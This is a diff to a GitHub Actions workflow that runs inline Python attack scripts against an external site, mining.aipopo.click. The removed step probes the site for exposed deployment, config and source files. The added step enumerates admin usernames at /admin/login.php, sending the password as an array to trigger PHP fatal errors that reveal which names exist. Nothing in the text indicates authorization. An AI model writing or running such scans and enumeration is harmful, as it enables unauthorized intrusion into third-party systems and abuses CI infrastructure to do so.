@@ -5,16 +5,12 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: scripts
+      - name: users
         run: |
           python3 - <<'PY'
           import requests
-          B='https://mining.aipopo.click'; names=['deploy.sh','install.sh','init.sh','setup.sh','build.sh','run.sh','start.sh','entrypoint.sh','Dockerfile','docker-compose.yml','docker-compose.yaml','README.md','DEPLOY.md','deploy.md','docs/README.md','package.json','composer.json','composer.lock','Makefile','Procfile','.gitignore','.htaccess']
-          paths=['/'+n for n in names]+['/backend/'+n for n in names]+['/config/'+n for n in names]
-          for p in paths[:110]:
-            try:
-              r=requests.get(B+p,timeout=8); sp=('CryptoMine' in r.text or len(r.content)==5075)
-              if r.status_code!=404 and not sp: print('SCR',p,r.status_code,len(r.content),'WAF' if '网站防火墙' in r.text else repr(r.text[:180]),flush=True)
-            except Exception: pass
-          print('SCRDONE',flush=True)
+          U='https://mining.aipopo.click/admin/login.php'
+          us=['admin','administrator','root','superadmin','manager','operator','finance','system','mining','aipopo','cryptomine','admin1','admin888','admin666','admin123','test','demo','user','editor','staff','boss','ceo','owner','webmaster','master','support','service','api','backend','panel']
+          for u in us:
+            r=requests.post(U,data={'username':u,'password[]':'x'},timeout=10); print('UOR',u,'FATAL' if 'Fatal error' in r.text else 'no',flush=True)
           PY
